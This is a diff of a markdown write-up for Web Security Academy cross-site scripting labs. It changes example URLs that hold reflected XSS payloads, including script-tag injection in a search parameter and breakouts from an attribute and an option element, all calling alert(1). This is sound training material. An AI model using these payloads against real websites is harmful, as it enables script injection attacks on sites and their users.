@@ -17,7 +17,7 @@ So by encapsulating `alert(1)` within script tags we pass the lab.
 
 - Url encoded, has been the default in the browser.
     ```
-    https://uuid.web-security-academy.net/?search=%3Cscript%3Ealert(1)%3C/script%3E
+    /?search=<script>alert(1)</script>
     ```
 
 </details>
@@ -74,7 +74,7 @@ viewed.***
         ```
     4. Craft the XSS payload based on the code above.
         ```
-        https://uuid.web-security-academy.net/?search="><script>alert(1)</script>
+        /?search="><script>alert(1)</script>
         ```
 
 > NOTE:<br>
@@ -138,11 +138,11 @@ viewed.***
         ```
     3. Craft the XSS payload.
         ```html
-        /product?productId=2&storeId=</option><option><script>alert(1)</script>
+        /?productId=2&storeId=</option><option><script>alert(1)</script>
         ```
 
 > NOTE:<br>
-> Trying things out, and observing changes in the page, it's best for crafting XSS payloads.
+> Trying things out, and observing changes in the page, it's best for crafting XSS payloads.<br>
 > In this case use *Inspector* `⌘ ⌥ C` and *search HTML* `⌘ F`.
 
 </details>
